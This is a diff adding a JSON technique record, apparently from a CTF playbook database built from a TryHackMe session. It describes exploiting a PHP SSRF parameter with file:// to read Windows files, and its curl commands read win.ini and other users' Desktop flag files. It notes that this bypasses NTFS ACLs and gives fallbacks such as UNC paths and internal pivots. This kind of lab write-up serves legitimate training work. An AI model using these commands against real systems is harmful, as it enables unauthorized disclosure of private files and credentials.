@@ -1,0 +1,297 @@
+{
+  "schema_version": "1.0",
+  "record_scope": "technique",
+  "search_visibility": "technique",
+  "aliases": [],
+  "related_techniques": [],
+  "required_evidence": [],
+  "prerequisite_checks": [],
+  "tool_details": [],
+  "expected_results": {
+    "success_criteria": [],
+    "artifacts": [],
+    "confidence": ""
+  },
+  "failure_modes": [],
+  "difficulty_rationale": "",
+  "estimated_time": {
+    "min_minutes": 0,
+    "max_minutes": 0,
+    "notes": ""
+  },
+  "secrets_policy": {
+    "scope": "technique",
+    "contains_live_secrets": false,
+    "redaction": "flags,credentials,tokens,private_keys",
+    "challenge_context_ref": ""
+  },
+  "challenge_context": {},
+  "quality_flags": [
+    "missing_required_evidence",
+    "missing_estimated_time"
+  ],
+  "id": "php-ssrf-file-wrapper-windows-local-read",
+  "technique_id": "TECH-E497AD16CF530C54",
+  "name": "PHP SSRF file:// wrapper for Windows local file disclosure",
+  "category": "web",
+  "schema_category": "",
+  "subcategory": "ssrf",
+  "platform": "PHP web application on Windows with a URL-fetch parameter",
+  "difficulty": "medium",
+  "os": "",
+  "services": [],
+  "technologies": [
+    "PHP",
+    "SSRF",
+    "file:// wrapper",
+    "Windows NTFS"
+  ],
+  "description": "A PHP endpoint accepts a URL and returns the fetched body. When the backend allows the file:// wrapper, an attacker can read local Windows files directly. Because the web server process often runs as SYSTEM or Administrator, it may read files under other users' profiles even when those users' NTFS ACLs deny normal access. This can disclose flags from Desktop directories without command execution.",
+  "concept": "Turn a URL-fetch SSRF into arbitrary local file read on Windows and recover flags from user profiles.",
+  "objective": "Turn a URL-fetch SSRF into arbitrary local file read on Windows and recover flags from user profiles.",
+  "prerequisites": [],
+  "indicators": [
+    "A search/fetch parameter such as r= or url= is reflected in the response.",
+    "The response contains the body of the fetched URL.",
+    "file:///C:/Windows/win.ini returns contents instead of an error.",
+    "The web server runs as a privileged Windows account."
+  ],
+  "flag_method": {
+    "method": "Read flag files directly through the file:// SSRF; no RCE is needed.",
+    "location": "C:/Users/<user>/Desktop/user.txt and C:/Users/<user>/Desktop/root.txt",
+    "format": "prefix{placeholder_body}"
+  },
+  "lessons_learned": [
+    "Always test file://, php://filter, and other wrappers when an app fetches URLs.",
+    "A privileged web server token can read files that the logged-in user cannot.",
+    "Windows paths work with forward slashes in file:// URLs.",
+    "Flag prefixes may be lowercase even when the challenge prompt shows uppercase; use the exact file content."
+  ],
+  "negative_results": [],
+  "source": {
+    "repository": "local",
+    "author": "ctf-hunter session",
+    "retrieved_at": "2026-12-03"
+  },
+  "source_urls": [],
+  "source_repository": "local",
+  "author": "ctf-hunter session",
+  "license": "",
+  "verification": {
+    "status": "tested",
+    "tested": true,
+    "notes": "Validated on TryHackMe Iron Corp: the admin search parameter r= fetched file:///C:/Windows/win.ini, then read user.txt and root.txt from Administrator and superadmin Desktop folders without RCE.",
+    "evidence": "Response contained win.ini; file reads returned lowercase thm{...} flags from the two Desktop paths.",
+    "method": "",
+    "independent": false,
+    "reproduced_at": "",
+    "evidence_level": "",
+    "reviewer": "",
+    "updated_at": "2026-12-03T14:37:20.227177+00:00"
+  },
+  "validation_status": "partially_verified",
+  "validation_notes": "Validated on TryHackMe Iron Corp: the admin search parameter r= fetched file:///C:/Windows/win.ini, then read user.txt and root.txt from Administrator and superadmin Desktop folders without RCE. Response contained win.ini; file reads returned lowercase thm{...} flags from the two Desktop paths.",
+  "when": {
+    "signals": [
+      "admin search panel fetches a URL",
+      "response reflects remote content",
+      "Windows host",
+      "file:// accepted"
+    ],
+    "services": [
+      "http",
+      "https"
+    ],
+    "os": "windows",
+    "not_for": []
+  },
+  "steps": [
+    {
+      "id": "identify-fetch",
+      "order": 1,
+      "phase": "analysis",
+      "title": "Identify the URL-fetch parameter",
+      "action": "Find the form or API that accepts a URL and returns its body. Record the parameter name and any authentication required.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "curl -s -u USER:PASS 'http://TARGET/search?r=http://example.com/'",
+      "commands": [
+        {
+          "shell": "curl -s -u USER:PASS 'http://TARGET/search?r=http://example.com/'",
+          "description": "",
+          "expected": "Fetched page content appears in the response."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Fetched page content appears in the response.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Inspect the HTML form and JavaScript for the parameter name; try POST as well as GET.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "test-file-wrapper",
+      "order": 2,
+      "phase": "exploitation",
+      "title": "Confirm file:// local read",
+      "action": "Submit a Windows local path through the file:// wrapper. win.ini is a reliable canary.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "curl -s -u USER:PASS --get 'http://TARGET/search' --data-urlencode 'r=file:///C:/Windows/win.ini'",
+      "commands": [
+        {
+          "shell": "curl -s -u USER:PASS --get 'http://TARGET/search' --data-urlencode 'r=file:///C:/Windows/win.ini'",
+          "description": "",
+          "expected": "The response contains [fonts] or [extensions] from win.ini."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "The response contains [fonts] or [extensions] from win.ini.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Try file://C:/..., file:///C:/..., or a UNC path; if only http is allowed, pivot to internal services.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "read-flags",
+      "order": 3,
+      "phase": "exploitation",
+      "title": "Read user and root flag files",
+      "action": "Use known Windows profile paths. The server token may bypass NTFS deny ACLs on other users' Desktop folders.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "for p in 'C:/Users/Administrator/Desktop/user.txt' 'C:/Users/superadmin/Desktop/root.txt'; do curl -s -u USER:PASS --get 'http://TARGET/search' --data-urlencode \"r=file:///$p\"; done",
+      "commands": [
+        {
+          "shell": "for p in 'C:/Users/Administrator/Desktop/user.txt' 'C:/Users/superadmin/Desktop/root.txt'; do curl -s -u USER:PASS --get 'http://TARGET/search' --data-urlencode \"r=file:///$p\"; done",
+          "description": "",
+          "expected": "Flag contents are returned directly; note the actual case of the prefix."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Flag contents are returned directly; note the actual case of the prefix.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Enumerate C:/Users via file:///C:/Users/ if directory listing works; try Desktop, Documents, and root.txt/user.txt variants.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "identify-fetch",
+      "order": 1,
+      "phase": "analysis",
+      "title": "Identify the URL-fetch parameter",
+      "action": "Find the form or API that accepts a URL and returns its body. Record the parameter name and any authentication required.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "curl -s -u USER:PASS 'http://TARGET/search?r=http://example.com/'",
+      "commands": [
+        {
+          "shell": "curl -s -u USER:PASS 'http://TARGET/search?r=http://example.com/'",
+          "description": "",
+          "expected": "Fetched page content appears in the response."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Fetched page content appears in the response.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Inspect the HTML form and JavaScript for the parameter name; try POST as well as GET.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "test-file-wrapper",
+      "order": 2,
+      "phase": "exploitation",
+      "title": "Confirm file:// local read",
+      "action": "Submit a Windows local path through the file:// wrapper. win.ini is a reliable canary.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "curl -s -u USER:PASS --get 'http://TARGET/search' --data-urlencode 'r=file:///C:/Windows/win.ini'",
+      "commands": [
+        {
+          "shell": "curl -s -u USER:PASS --get 'http://TARGET/search' --data-urlencode 'r=file:///C:/Windows/win.ini'",
+          "description": "",
+          "expected": "The response contains [fonts] or [extensions] from win.ini."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "The response contains [fonts] or [extensions] from win.ini.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Try file://C:/..., file:///C:/..., or a UNC path; if only http is allowed, pivot to internal services.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "read-flags",
+      "order": 3,
+      "phase": "exploitation",
+      "title": "Read user and root flag files",
+      "action": "Use known Windows profile paths. The server token may bypass NTFS deny ACLs on other users' Desktop folders.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "for p in 'C:/Users/Administrator/Desktop/user.txt' 'C:/Users/superadmin/Desktop/root.txt'; do curl -s -u USER:PASS --get 'http://TARGET/search' --data-urlencode \"r=file:///$p\"; done",
+      "commands": [
+        {
+          "shell": "for p in 'C:/Users/Administrator/Desktop/user.txt' 'C:/Users/superadmin/Desktop/root.txt'; do curl -s -u USER:PASS --get 'http://TARGET/search' --data-urlencode \"r=file:///$p\"; done",
+          "description": "",
+          "expected": "Flag contents are returned directly; note the actual case of the prefix."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Flag contents are returned directly; note the actual case of the prefix.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Enumerate C:/Users via file:///C:/Users/ if directory listing works; try Desktop, Documents, and root.txt/user.txt variants.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "curl",
+    "Burp Suite",
+    "python3"
+  ],
+  "playbook_type": "technique",
+  "success_count": 2,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-12-03T14:37:20.231551+00:00",
+  "updated_at": "2026-12-03T14:37:20.281844+00:00"
+}
